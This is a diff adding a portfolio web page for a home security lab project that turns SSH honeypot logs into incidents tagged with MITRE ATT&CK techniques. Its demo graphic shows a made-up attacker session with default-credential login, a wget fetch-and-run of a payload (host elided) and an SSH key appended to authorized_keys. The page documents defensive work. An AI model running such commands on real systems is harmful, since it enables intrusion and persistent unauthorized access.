@@ -1,0 +1,156 @@
+<!doctype html>
+<!-- Written by build.mjs from data.mjs and pages.mjs. Change those, not this file. -->
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self'; style-src 'self'; font-src 'self'; script-src 'self'; base-uri 'none'; form-action 'none'" />
+    <title>Home Security Lab, Anoushah Wasif</title>
+    <meta name="description" content="Turns what attackers do in an SSH honeypot into incidents tagged with MITRE ATT&amp;CK techniques, with the evidence for each tag." />
+    <meta name="theme-color" content="#ffffff" />
+    <meta property="og:title" content="Home Security Lab, Anoushah Wasif" />
+    <meta property="og:description" content="Turns what attackers do in an SSH honeypot into incidents tagged with MITRE ATT&amp;CK techniques, with the evidence for each tag." />
+    <meta property="og:type" content="website" />
+    <meta property="og:url" content="https://anoushahwasif.github.io/projects/home-security-lab.html" />
+    <meta property="og:image" content="https://anoushahwasif.github.io/img/share.png" />
+    <meta name="twitter:card" content="summary_large_image" />
+    <link rel="canonical" href="https://anoushahwasif.github.io/projects/home-security-lab.html" />
+    <link rel="icon" href="../img/icon.svg" type="image/svg+xml" />
+    <link rel="preload" href="../fonts/bricolage-grotesque.woff2" as="font" type="font/woff2" crossorigin />
+    <link rel="preload" href="../fonts/hanken-grotesk.woff2" as="font" type="font/woff2" crossorigin />
+    <link rel="stylesheet" href="../styles.css" />
+    <script src="../theme.js"></script>
+  </head>
+  <body>
+    <a class="skip" href="#main">Skip to the project</a>
+    <header class="wrap">
+      <div class="top">
+        <a class="name" href="../#top" id="top">Anoushah Wasif</a>
+        <nav aria-label="Main">
+          <a href="../#projects">Projects</a>
+          <a href="../#work">Work</a>
+          <a href="../#skills">Skills</a>
+          <a href="../#education">Education</a>
+          <a href="#contact">Contact</a>
+        </nav>
+        <button class="theme" type="button" hidden></button>
+      </div>
+      <div class="hero">
+        <div>
+          <p class="back"><a href="../#projects">All projects</a></p>
+          <h1>Home Security Lab</h1>
+          <p>Turns what attackers do in an SSH honeypot into incidents tagged with MITRE ATT&amp;CK techniques, with the evidence for each tag.</p>
+          <p class="actions">
+            <a class="main" href="https://github.com/AnoushahWasif/home-security-lab">See the code</a>
+            <a href="https://github.com/AnoushahWasif/home-security-lab/blob/main/docs/ARCHITECTURE.md">The design</a>
+          </p>
+        </div>
+        <div class="demo">
+          <fieldset>
+            <legend class="hidden">Home Security Lab</legend>
+            <label><input type="radio" name="demo" value="off" /> The commands</label>
+            <label><input type="radio" name="demo" value="on" checked /> The incident</label>
+          </fieldset>
+          <svg viewBox="0 0 640 362" class="visual" role="img" aria-label="An attacker logs in as root and types three commands. The report turns them into four steps with MITRE ATT and CK ids: password guessing, asking what machine it is, downloading a program, and adding its own SSH key.">
+    <g class="scene-off">
+    <text x="28" y="50" class="soft">What the attacker typed</text><rect x="28" y="66" width="584" height="214" rx="12" class="panel"/>
+    <text x="50" y="108" class="mono bold">root / root</text><text x="50" y="158" class="mono">uname -a; cat /proc/cpuinfo</text><text x="50" y="208" class="mono">wget http://…/x86; ./x86</text><text x="50" y="258" class="mono">echo &quot;ssh-rsa AAAA…&quot; >> authorized_keys</text>
+    <text x="28" y="330" class="bold">Nine seconds. What happened here?</text></g><g class="scene-on">
+    <text x="28" y="50" class="soft">The incident</text><rect x="28" y="66" width="584" height="214" rx="12" class="tint-bad box-bad"/>
+    <text x="50" y="108" class="bold bad">Got in as root on the third try</text><text x="590" y="108" class="end mono">T1110.001</text><text x="50" y="158" class="">Asked what machine it is</text><text x="590" y="158" class="end mono">T1082</text><text x="50" y="208" class="">Downloaded a program</text><text x="590" y="208" class="end mono">T1105</text><text x="50" y="258" class="">Added its own SSH key</text><text x="590" y="258" class="end mono">T1098.004</text>
+    <text x="28" y="330" class="bold good">Four steps, each tied to a known technique.</text></g>
+  </svg>
+          <p>A made-up session from the project’s test logs, shortened. No real attacker is shown.</p>
+        </div>
+      </div>
+      <dl class="facts">
+        <div><dt>Made for</dt><dd>Learning how attacks look</dd></div>
+<div><dt>Reads</dt><dd>Cowrie honeypot logs</dd></div>
+<div><dt>Knows</dt><dd>16 ATT&amp;CK techniques</dd></div>
+<div><dt>Automated tests</dt><dd>More than 510</dd></div>
+      </dl>
+    </header>
+
+    <main class="wrap" id="main">
+      <section aria-labelledby="problem">
+        <h2 id="problem">The problem</h2>
+        <div class="prose"><p>Any server with SSH open to the internet gets attacked within hours. A honeypot is a fake one that lets attackers in and writes down what they do.</p>
+<p>The writing down is the easy part. The logs are hard to use:</p></div>
+        <ul class="points three">
+          <li><h3>Too much, too raw</h3><p>Every login, command and download is its own line. The story is spread over many of them.</p></li>
+<li><h3>Labels need proof</h3><p>Saying “this is a miner” is easy. Showing which command proves it is harder.</p></li>
+<li><h3>Sharing can leak</h3><p>A report can give away addresses, or carry a live link to malware.</p></li>
+        </ul>
+      </section>
+
+      <section aria-labelledby="how">
+        <h2 id="how">How it works</h2>
+        <div class="prose"><p>A fake shell records what attackers do. The pipeline puts each visit together, tags it with known techniques and writes a report that’s safe to share.</p></div>
+        <div class="flow"><svg viewBox="0 0 1144 420" class="visual across" role="img" aria-label="An attacker connects over SSH to a fake shell that records everything. The pipeline sorts the lines into sessions, tags each one with up to 16 known techniques using rules that need evidence, and groups sessions into campaigns. The result is a report with no attacker addresses."><rect x="196" y="28" width="752" height="364" rx="18" class="panel"/><text x="220" y="66" class="bold good">Home Security Lab</text><rect x="24" y="92" width="116" height="84" rx="12" class="panel lit"/><text x="82" y="128" class="mid bold">Attacker</text><text x="82" y="156" class="mid soft note">over SSH</text><rect x="1004" y="92" width="116" height="84" rx="12" class="panel lit"/><text x="1062" y="128" class="mid bold">Report</text><text x="1062" y="156" class="mid soft note">to share</text><rect x="220" y="92" width="164" height="84" rx="12" class="gate"/><text x="302" y="128" class="mid bold">Fake shell</text><text x="302" y="156" class="mid soft note">Cowrie records</text><rect x="400" y="92" width="164" height="84" rx="12" class="gate"/><text x="482" y="128" class="mid bold">Sort sessions</text><text x="482" y="156" class="mid soft note">Who did what</text><path d="M384 134L400 134" class="wire"/><rect x="580" y="92" width="164" height="84" rx="12" class="gate"/><text x="662" y="128" class="mid bold">Tag them</text><text x="662" y="156" class="mid soft note">16 techniques</text><path d="M564 134L580 134" class="wire"/><rect x="760" y="92" width="164" height="84" rx="12" class="gate"/><text x="842" y="128" class="mid bold">Group them</text><text x="842" y="156" class="mid soft note">Same campaign</text><path d="M744 134L760 134" class="wire"/><path d="M140 134L218 134" class="wire"/><path d="M210 127L218 134L210 141" class="wire"/><path d="M924 134L1002 134" class="wire"/><path d="M994 127L1002 134L994 141" class="wire"/><rect x="400" y="226" width="344" height="84" rx="12" class="panel lit"/><text x="572" y="262" class="mid bold">Rules with evidence</text><text x="572" y="290" class="mid soft note">No evidence, no tag</text><path d="M662 226L662 178" class="wire"/><path d="M669 186L662 178L655 186" class="wire"/><path d="M220 334L924 334" class="wire thin"/><text x="572" y="370" class="mid soft">If a real address would end up in the report, nothing is written</text></svg><svg viewBox="0 0 400 774" class="visual down" role="img" aria-label="An attacker connects over SSH to a fake shell that records everything. The pipeline sorts the lines into sessions, tags each one with up to 16 known techniques using rules that need evidence, and groups sessions into campaigns. The result is a report with no attacker addresses."><rect x="20" y="20" width="360" height="62" rx="12" class="panel lit"/><text x="200" y="58" class="mid bold">Attacker over SSH</text><rect x="8" y="124" width="384" height="526" rx="18" class="panel"/><text x="376" y="160" class="end bold good">Home Security Lab</text><rect x="24" y="180" width="172" height="84" rx="12" class="gate"/><text x="110" y="216" class="mid bold">Fake shell</text><text x="110" y="244" class="mid soft note">Cowrie records</text><rect x="24" y="282" width="172" height="84" rx="12" class="gate"/><text x="110" y="318" class="mid bold">Sort sessions</text><text x="110" y="346" class="mid soft note">Who did what</text><path d="M110 264L110 282" class="wire"/><rect x="24" y="384" width="172" height="84" rx="12" class="gate"/><text x="110" y="420" class="mid bold">Tag them</text><text x="110" y="448" class="mid soft note">16 techniques</text><path d="M110 366L110 384" class="wire"/><rect x="24" y="486" width="172" height="84" rx="12" class="gate"/><text x="110" y="522" class="mid bold">Group them</text><text x="110" y="550" class="mid soft note">Same campaign</text><path d="M110 468L110 486" class="wire"/><path d="M110 82L110 178" class="wire"/><path d="M103 170L110 178L117 170" class="wire"/><path d="M110 570L110 690" class="wire"/><path d="M103 682L110 690L117 682" class="wire"/><rect x="216" y="384" width="160" height="84" rx="12" class="panel lit"/><text x="296" y="420" class="mid bold">Rules</text><text x="296" y="448" class="mid soft note">With evidence</text><path d="M216 426L198 426" class="wire"/><path d="M206 433L198 426L206 419" class="wire"/><text x="256" y="606" class="mid soft">No address gets</text><text x="256" y="632" class="mid soft">into the report</text><rect x="20" y="692" width="360" height="62" rx="12" class="panel lit"/><text x="200" y="730" class="mid bold">Report to share</text></svg></div>
+        <ol class="points three">
+          <li><h3>Record</h3><p>Cowrie plays a real server. Downloaded files are never run, and only their fingerprints are kept.</p></li>
+<li><h3>Sort into sessions</h3><p>Logins, commands and downloads from one visit become one story, in order.</p></li>
+<li><h3>Tag</h3><p>16 rules match MITRE ATT&amp;CK techniques. Each tag points at the login or command behind it.</p></li>
+<li><h3>Group</h3><p>Visits that share a key, a file or the same commands are linked into one campaign.</p></li>
+<li><h3>Describe</h3><p>Each session gets a sentence or two in plain words, from fixed templates.</p></li>
+<li><h3>Check and share</h3><p>The report is one web page. If a live address would be in it, nothing is written.</p></li>
+        </ol>
+      </section>
+
+      <section aria-labelledby="results">
+        <h2 id="results">Results so far</h2>
+        <ul class="figures">
+          <li><strong>16</strong> <span>ATT&amp;CK techniques found by rule, each with its evidence</span></li>
+<li><strong>160</strong> <span>made-up sessions in the sample report, sorted and tagged from start to end</span></li>
+<li><strong>2 of 2</strong> <span>planted campaigns found in it, one by its file and one by its SSH key</span></li>
+        </ul>
+        <div class="measured">
+          <table>
+            <caption>What the sample report shows</caption>
+            <thead><tr><th scope="col">Technique</th><th scope="col">Sessions</th></tr></thead>
+            <tbody>
+              <tr><th scope="row">Used a working login</th><td>65 of 160</td></tr>
+<tr><th scope="row">Asked what machine it is</th><td>65 of 160</td></tr>
+<tr><th scope="row">Guessed passwords</th><td>41 of 160</td></tr>
+<tr><th scope="row">Downloaded a program</th><td>38 of 160</td></tr>
+<tr><th scope="row">Added an SSH key</th><td>27 of 160</td></tr>
+            </tbody>
+          </table>
+          <div>
+            <h3>What was measured</h3>
+            <p>These counts come from logs I generated, so they show that the pipeline works, not how real attackers behave.</p>
+<p>The cloud part is written in Terraform and checked in CI. Putting it online is the next step, and real numbers will replace these.</p>
+<p>Tests also run every command over logs full of addresses, and fail if a live one gets out.</p>
+            <p><a href="https://github.com/AnoushahWasif/home-security-lab#results">All results and how to run them</a></p>
+          </div>
+        </div>
+      </section>
+
+      <section aria-labelledby="decisions">
+        <h2 id="decisions">Decisions that mattered</h2>
+        <ul class="points">
+          <li><h3>Rules before AI</h3><p>A tag that names its evidence can be checked by anyone. A guess from a model can’t.</p></li>
+<li><h3>Attacks can’t go back out</h3><p>The server’s network rules only allow what the honeypot needs, so it can’t be used against others.</p></li>
+<li><h3>No address leaves</h3><p>Links and addresses are written so they can’t be clicked, and lookups happen offline.</p></li>
+<li><h3>Any writer is untrusted</h3><p>If an AI model writes the summaries later, made-up ids or addresses get its text thrown away.</p></li>
+        </ul>
+      </section>
+
+      <section aria-labelledby="built">
+        <h2 id="built">Built with</h2>
+        <ul class="tech" aria-label="Built with"><li>Python</li><li>Cowrie</li><li>MITRE ATT&amp;CK</li><li>Terraform</li><li>AWS</li><li>uv</li><li>pytest</li><li>GitHub Actions</li></ul>
+      </section>
+    </main>
+
+    <footer id="contact">
+      <div class="wrap">
+        <h2>Get in touch</h2>
+        <p class="email"><a href="mailto:anoushahwasif@gmail.com">anoushahwasif@gmail.com</a></p>
+        <p class="profiles"><a href="https://github.com/AnoushahWasif">GitHub</a>
+<a href="https://www.linkedin.com/in/anoushah-wasif-42395b1b8">LinkedIn</a>
+<a href="https://www.kaggle.com/anoushah">Kaggle</a>
+        <a href="../Anoushah_Wasif_CV.pdf">CV (PDF)</a></p>
+      </div>
+    </footer>
+  </body>
+</html>
